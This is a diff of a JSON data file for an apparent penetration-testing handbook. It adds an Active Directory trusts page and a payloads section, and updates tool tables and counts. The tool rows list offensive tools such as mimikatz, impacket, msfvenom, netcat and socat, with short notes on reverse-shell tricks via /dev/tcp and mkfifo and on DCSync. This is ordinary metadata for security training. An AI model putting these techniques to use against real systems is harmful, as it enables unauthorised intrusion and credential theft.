+       "type": "ul",
+       "items": [
+        "`nltest /?`, `impacket-ticketer -h`, `impacket-raiseChild -h`.",
+        "Mimikatz:",
+        "Impacket:",
+        "AD trust direction and SID filtering:",
+        "Kerberos double hop:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ad-trusts-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `impacket-ticketer`, `impacket-secretsdump`, `impacket-lookupsid`, `impacket-raiseChild`, `impacket-psexec`, `ldapsearch`, `nxc` and `klist`. Mimikatz, `nltest` and the PowerShell AD module are Windows-side and were not executed here. No trust was abused, so every step is **Documented**. Trust direction, SID filtering, selective authentication and delegation are environment dependent; Steps 02–07 are **Advanced** because they cross a domain boundary."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 8,
+   "commandCount": 13
   },
   {
    "id": "4011e51238b58177854fcfe83c31ef5d",
@@ -36577,7 +37471,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "399"
+         "414"
         ]
        ]
       },
@@ -36719,7 +37613,7 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Troubleshooting, Nmap, Vulnerability Assessment, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Common Web Applications, Active Directory, Tunneling & Pivoting"
+         "Troubleshooting, Nmap, Vulnerability Assessment, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Common Web Applications, Payloads & Web Shells, Active Directory, Tunneling & Pivoting"
         ],
         [
          "**Node.js**",
@@ -36911,7 +37805,7 @@
          "Kali / Linux",
          "user; root for psexec, smbserver and ntlmrelayx (ports 445/80)",
          "Kali and Debian install impacket-<module> wrappers; a source checkout or upstream pip install gives <module>.py. The arguments are identical.",
-         "NFS, Databases, RDP, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, Windows Privilege Escalation"
+         "NFS, Databases, RDP, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation"
         ],
         [
          "**NetExec**",
@@ -36920,7 +37814,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting, Credential Hunting"
+         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting, Credential Hunting"
         ],
         [
          "**rpcclient**",
@@ -37031,7 +37925,7 @@
          "Kali / Linux",
          "user",
          "AD answers LDAP on 389/636/3268; use -x for simple bind.",
-         "Active Directory"
+         "Active Directory, AD Trusts"
         ],
         [
          "**Neo4j**",
@@ -37517,7 +38411,7 @@
          "Kali / Linux",
          "user",
          "First start initialises the database and can take minutes. The exam rules restrict mass scanners and Metasploit modules — read them first.",
-         "RDP, IPMI, Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Bleeding Edge Vulnerabilities, Windows Privilege Escalation, Tunneling & Pivoting"
+         "RDP, IPMI, Common Web Applications, Exploit Research & Payload Handling, Payloads & Web Shells, Metasploit Framework, Bleeding Edge Vulnerabilities, Windows Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**msfvenom**",
@@ -37526,7 +38420,7 @@
          "Kali / Linux",
          "user",
          "Payload and encoder names change between releases (x64/x86 sha1 encoders are gone); msfvenom -l payloads is authoritative.",
-         "Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Bleeding Edge Vulnerabilities"
+         "Common Web Applications, Exploit Research & Payload Handling, Payloads & Web Shells, Metasploit Framework, Bleeding Edge Vulnerabilities"
         ],
         [
          "**Ncat**",
@@ -37544,7 +38438,7 @@
          "Kali / Linux",
          "user; root to bind low ports",
          "OpenBSD netcat has no -e; use mkfifo or the bash /dev/tcp trick. -w sets a timeout.",
-         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Rsync, r-services, VNC & X11, File Inclusion, Command Injection, Common Web Applications, Exploit Research & Payload Handling, Shells & File Transfer, File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Rsync, r-services, VNC & X11, File Inclusion, Command Injection, Common Web Applications, Exploit Research & Payload Handling, Payloads & Web Shells, Shells & File Transfer, File Transfer, Tunneling & Pivoting"
         ],
         [
          "**netstat**",
@@ -37589,7 +38483,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Linux Privilege Escalation, Tunneling & Pivoting, Credential Hunting, Password Managers"
+         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Payloads & Web Shells, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Linux Privilege Escalation, Tunneling & Pivoting, Credential Hunting, Password Managers"
         ],
         [
          "**rlwrap**",
@@ -37598,7 +38492,7 @@
          "Kali / Linux",
          "user",
          "Gives history and line editing to shells and clients that have none; it is not a PTY fix on its own.",
-         "Exploit Research & Payload Handling"
+         "Exploit Research & Payload Handling, Payloads & Web Shells"
         ],
         [
          "**rpivot**",
@@ -37643,7 +38537,7 @@
          "Kali / Linux",
          "user; root to bind low ports",
          "The TCP4-LISTEN,reuseaddr,fork + EXEC:pty pair is what makes a shell stable.",
-         "Shells & File Transfer, Tunneling & Pivoting"
+         "Payloads & Web Shells, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**ss**",
@@ -37826,7 +38720,7 @@
          "Windows",
          "user",
          "Shows the current logon session's tickets; purge with klist purge (not /purge).",
-         "Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate"
+         "Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, AD Trusts"
         ],
         [
          "**mimikatz**",
@@ -37835,7 +38729,7 @@
          "Windows",
          "local administrator (SYSTEM for some modules)",
          "Almost always blocked by AV/Defender; lsadump::dcsync also needs DCSync rights or a DC.",
-         "Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Windows Privilege Escalation, Passwords & Hashes, Credential Hunting"
+         "Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation, Passwords & Hashes, Credential Hunting"
         ],
         [
          "**msiexec**",
@@ -38205,6 +39099,14 @@
    "label": "File Transfer"
   },
   {
+   "id": "payloads",
+   "label": "Payloads"
+  },
+  {
+   "id": "trusts",
+   "label": "AD Trusts"
+  },
+  {
    "id": "impacket",
    "label": "Impacket"
   },
@@ -38324,9 +39226,9 @@
    "icon": "💥",
    "order": 50,
    "description": "Turn a vulnerability into a shell: research, frameworks, payloads and getting files onto the target.",
-   "pageCount": 4,
-   "stepCount": 43,
-   "commandCount": 48
+   "pageCount": 5,
+   "stepCount": 50,
+   "commandCount": 60
   },
   {
    "id": "ad",
@@ -38334,9 +39236,9 @@
    "icon": "🏰",
    "order": 60,
    "description": "Domain enumeration, BloodHound, delegation, ACLs and the paths that lead from a user account to Domain Admin.",
-   "pageCount": 5,
-   "stepCount": 94,
-   "commandCount": 104
+   "pageCount": 6,
+   "stepCount": 102,
+   "commandCount": 117
   },
   {
    "id": "privesc",
